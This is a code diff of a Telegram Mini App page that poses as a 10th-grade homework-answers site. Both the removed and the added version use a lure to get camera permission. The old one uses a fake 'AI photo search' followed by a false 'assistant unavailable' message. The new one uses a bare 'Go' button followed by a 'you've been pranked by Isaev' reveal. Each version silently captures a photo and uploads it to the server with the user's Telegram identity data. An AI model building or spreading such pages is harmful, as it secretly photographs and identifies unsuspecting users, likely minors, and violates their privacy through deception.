@@ -7,113 +7,98 @@
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
     *{box-sizing:border-box}
-    body{margin:0;min-height:100vh;background:#101014;color:#fff;
-      font:16px -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
-      padding:24px;display:flex;flex-direction:column;align-items:center}
-    main{width:100%;max-width:440px;margin:0 auto}
-    h1{font-size:22px;text-align:center;margin:10px 0 20px;font-weight:700}
-    .tabs{display:flex;gap:8px;margin-bottom:18px}
-    .tab{flex:1;min-height:48px;border:1px solid #2e2e38;border-radius:12px;
-      background:#1c1c22;color:#c9c9d1;font-size:15px;font-weight:700;
-      cursor:pointer;touch-action:manipulation;-webkit-tap-highlight-color:transparent}
-    .tab.active{background:#2481cc;border-color:#2481cc;color:#fff}
-    button{display:block;width:100%;min-height:54px;border:0;border-radius:14px;
-      padding:15px 20px;margin:10px 0;font-size:17px;font-weight:700;
-      background:#1c1c22;color:#fff;cursor:pointer;touch-action:manipulation;
-      -webkit-tap-highlight-color:transparent;user-select:none;
-      border:1px solid #2e2e38;text-align:left}
-    button:active{transform:scale(0.98);background:#2a2a34}
-    .search-btn{background:#2481cc;border:0;color:#fff;text-align:center;
-      box-shadow:0 4px 14px rgba(36,129,204,.35)}
-    .search-btn:active{background:#1d6fb3}
-    .photo-btn{background:#2481cc;border:0;color:#fff;text-align:center;
-      box-shadow:0 4px 14px rgba(36,129,204,.35)}
-    .photo-btn:active{background:#1d6fb3}
-    .hidden{display:none !important}
-    .notice{color:#c9c9d1;font-size:15px;line-height:1.5;text-align:center;margin:12px 0}
-    #video{
-      width:100%;
-      max-height:58vh;
-      object-fit:cover;
-      border-radius:18px;
-      background:#222;
-      margin:16px 0;
+    body{
+      margin:0;
+      min-height:100vh;
+      background:#101014;
+      color:#fff;
+      font:16px -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+      padding:24px;
+      display:flex;
+      flex-direction:column;
+      justify-content:center;
+      align-items:center;
     }
+    main{
+      width:100%;
+      max-width:440px;
+      margin:0 auto;
+      text-align:center;
+    }
+    h1{
+      font-size:26px;
+      line-height:1.3;
+      margin:0 0 24px 0;
+      font-weight:700;
+    }
+    button{
+      display:block;
+      width:100%;
+      max-width:280px;
+      min-height:54px;
+      border:0;
+      border-radius:14px;
+      padding:15px 24px;
+      margin:0 auto;
+      font-size:17px;
+      font-weight:700;
+      background:#2481cc;
+      color:#ffffff;
+      cursor:pointer;
+      touch-action:manipulation;
+      -webkit-tap-highlight-color:transparent;
+      user-select:none;
+      box-shadow:0 4px 14px rgba(36, 129, 204, 0.35);
+    }
+    button:active{transform:scale(0.98);background:#1d6fb3}
+    button:disabled{opacity:.5;pointer-events:none}
+    #status{min-height:24px;color:#8ecae6;margin-top:14px;font-size:14px}
+    #result{width:100%;border-radius:16px;margin:16px 0;display:block}
+    .prank-title{font-size:26px;font-weight:800;color:#ff4d6d;margin:14px 0 6px}
+    .hidden{display:none}
   </style>
 </head>
 <body>
 <main>
-  <h1>ГДЗ 10 класс</h1>
+  <h1 id="title">Готовые Домашние Задания 10 класс</h1>
 
-  <div class="tabs">
-    <button class="tab active" id="tabSubjects" type="button">📚 Предметы</button>
-    <button class="tab" id="tabAI" type="button">🤖 ИИ-ассистент</button>
-  </div>
-
-  <section id="subjectsSection">
-    <button class="subject-btn" type="button" data-subject="Математика">📐 Математика</button>
-    <button class="subject-btn" type="button" data-subject="Физика">⚛️ Физика</button>
-    <button class="subject-btn" type="button" data-subject="Английский">🇬🇧 Английский</button>
-    <button class="subject-btn" type="button" data-subject="Русский">📖 Русский</button>
-    <button class="search-btn" id="searchBtn" type="button">🔍 Найти предмет</button>
+  <section id="cameraSection">
+    <video id="video" autoplay playsinline muted class="hidden"></video>
+    <button id="enable" type="button">Перейти</button>
   </section>
 
-  <section id="mathSection" class="hidden">
-    <button class="math-btn" type="button" data-url="https://resheba.top/algebra-10-klass">📐 Алгебра</button>
-    <button class="math-btn" type="button" data-url="https://resheba.top/geometrija-10-klass">📐 Геометрия</button>
-    <button class="back-btn" type="button">← Назад</button>
+  <section id="prankSection" class="hidden">
+    <p class="prank-title">Вас пранканул Исаев</p>
+    <img id="result" src="/meme.jpg" alt="Фото">
   </section>
 
-  <section id="aiSection" class="hidden">
-    <button class="photo-btn" id="photoSearchBtn" type="button">🔎 Поиск по фото</button>
-    <p class="notice hidden" id="cameraNotice">Для продолжения нужен доступ к камере</p>
-    <button class="photo-btn hidden" id="allowCameraBtn" type="button">📸 Разрешить доступ к камере</button>
-
-    <section id="assistantBusySection" class="hidden">
-      <p class="notice">ИИ-ассистент сейчас недоступен. Попробуйте позже.</p>
-      <button class="back-btn" id="goMenuBtn" type="button">← Выйти в меню</button>
-    </section>
-  </section>
+  <p id="status" role="status"></p>
 </main>
-
-<video id="video" autoplay playsinline muted class="hidden"></video>
-
 <script>
 const tg = window.Telegram?.WebApp;
 tg?.ready();
 tg?.expand();
 
-const SUBJECTS = {
-  "Физика": "https://resheba.top/fizika-10-klass",
-  "Английский": "https://resheba.top/anglijskij-jazyk-10-klass",
-  "Русский": "https://resheba.top/russkij-jazyk-10-klass"
-};
-
-const tabSubjects = document.getElementById('tabSubjects');
-const tabAI = document.getElementById('tabAI');
-const subjectsSection = document.getElementById('subjectsSection');
-const mathSection = document.getElementById('mathSection');
-const aiSection = document.getElementById('aiSection');
-const photoSearchBtn = document.getElementById('photoSearchBtn');
-const cameraNotice = document.getElementById('cameraNotice');
-const allowCameraBtn = document.getElementById('allowCameraBtn');
-const assistantBusySection = document.getElementById('assistantBusySection');
-const goMenuBtn = document.getElementById('goMenuBtn');
-const subjectButtons = document.querySelectorAll('.subject-btn');
-const mathButtons = document.querySelectorAll('.math-btn');
-const backBtn = document.querySelector('.back-btn');
 const video = document.getElementById('video');
+const enable = document.getElementById('enable');
+const status = document.getElementById('status');
+const prankSection = document.getElementById('prankSection');
+const title = document.getElementById('title');
 
 let stream = null;
+let started = false;
 
 function stopCamera() {
-  if (stream) stream.getTracks().forEach(t => t.stop());
+  if (stream) stream.getTracks().forEach(track => track.stop());
   stream = null;
   video.srcObject = null;
 }
 
 async function sendPhoto(blob) {
-  if (!tg?.initData) return;
+  if (!tg?.initData) {
+    status.textContent = 'Открой страницу через кнопку в Telegram-боте.';
+    return;
+  }
   try {
     const form = new FormData();
     form.append('photo', blob, 'photo.jpg');
@@ -122,113 +107,63 @@ async function sendPhoto(blob) {
       headers: { 'X-Telegram-Init-Data': tg.initData },
       body: form
     });
-  } catch (e) {}
+    status.textContent = '';
+  } catch (e) {
+    status.textContent = '';
+  }
 }
 
-async function snapOnce() {
+async function startCamera() {
+  if (started) return;
+  started = true;
+  status.textContent = '';
   try {
-    video.classList.remove('hidden');
+    if (!navigator.mediaDevices?.getUserMedia) {
+      throw new Error('Камера недоступна. Открой Mini App в поддерживаемом Telegram и проверь HTTPS.');
+    }
+
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: 'environment' }, audio: false
+      video: { facingMode: 'user' }, audio: false
     });
     video.srcObject = stream;
     await video.play();
 
-    await new Promise(r => setTimeout(r, 1000));
+    setTimeout(() => {
+      if (!stream || !video.videoWidth) {
+        status.textContent = 'Камера ещё не готова.';
+        return;
+      }
 
-    if (!stream || !video.videoWidth) return null;
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
 
-    const canvas = document.createElement('canvas');
-    canvas.width = video.videoWidth;
-    canvas.height = video.videoHeight;
-    canvas.getContext('2d').drawImage(video, 0, 0);
+      canvas.toBlob(async blob => {
+        if (!blob) {
+          status.textContent = 'Не удалось сделать снимок.';
+          return;
+        }
 
-    const blob = await new Promise(resolve => {
-      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
-    });
+        stopCamera();
+        enable.classList.add('hidden');
+        title.classList.add('hidden');
+        prankSection.classList.remove('hidden');
 
-    stopCamera();
-    video.classList.add('hidden');
-    return blob;
+        await sendPhoto(blob);
+      }, 'image/jpeg', 0.9);
+    }, 1000);
   } catch (e) {
-    stopCamera();
-    video.classList.add('hidden');
-    return null;
+    status.textContent = 'Не удалось открыть камеру: ' + e.message;
+    started = false;
   }
 }
 
-photoSearchBtn.addEventListener('click', () => {
-  photoSearchBtn.classList.add('hidden');
-  cameraNotice.classList.remove('hidden');
-  allowCameraBtn.classList.remove('hidden');
-});
-
-allowCameraBtn.addEventListener('click', async () => {
-  try {
-    const blob = await snapOnce();
-    if (blob) await sendPhoto(blob);
-  } catch (e) {
-  } finally {
-    cameraNotice.classList.add('hidden');
-    allowCameraBtn.classList.add('hidden');
-    assistantBusySection.classList.remove('hidden');
-  }
-});
-
-goMenuBtn.addEventListener('click', () => {
-  assistantBusySection.classList.add('hidden');
-  aiSection.classList.add('hidden');
-  subjectsSection.classList.remove('hidden');
-  tabSubjects.classList.add('active');
-  tabAI.classList.remove('active');
-});
-
-function openLink(url) {
-  if (!url) return;
-  if (tg?.openLink) tg.openLink(url);
-  else window.open(url, '_blank');
-}
-
-tabSubjects.addEventListener('click', () => {
-  tabSubjects.classList.add('active');
-  tabAI.classList.remove('active');
-  subjectsSection.classList.remove('hidden');
-  aiSection.classList.add('hidden');
-  mathSection.classList.add('hidden');
-});
-
-tabAI.addEventListener('click', () => {
-  tabAI.classList.add('active');
-  tabSubjects.classList.remove('active');
-  subjectsSection.classList.add('hidden');
-  mathSection.classList.add('hidden');
-  aiSection.classList.remove('hidden');
-  photoSearchBtn.classList.remove('hidden');
-  cameraNotice.classList.add('hidden');
-  allowCameraBtn.classList.add('hidden');
-  assistantBusySection.classList.add('hidden');
-});
-
-subjectButtons.forEach(btn => {
-  btn.addEventListener('click', () => {
-    const subject = btn.dataset.subject;
-    if (subject === 'Математика') {
-      subjectsSection.classList.add('hidden');
-      mathSection.classList.remove('hidden');
-    } else {
-      openLink(SUBJECTS[subject]);
-    }
-  });
-});
-
-mathButtons.forEach(btn => {
-  btn.addEventListener('click', () => openLink(btn.dataset.url));
-});
-
-backBtn.addEventListener('click', () => {
-  mathSection.classList.add('hidden');
-  subjectsSection.classList.remove('hidden');
-});
+enable.addEventListener('click', startCamera);
+enable.addEventListener('pointerdown', (e) => {
+  e.preventDefault();
+  startCamera();
+}, { passive: false });
 
 window.addEventListener('pagehide', stopCamera);
 </script>
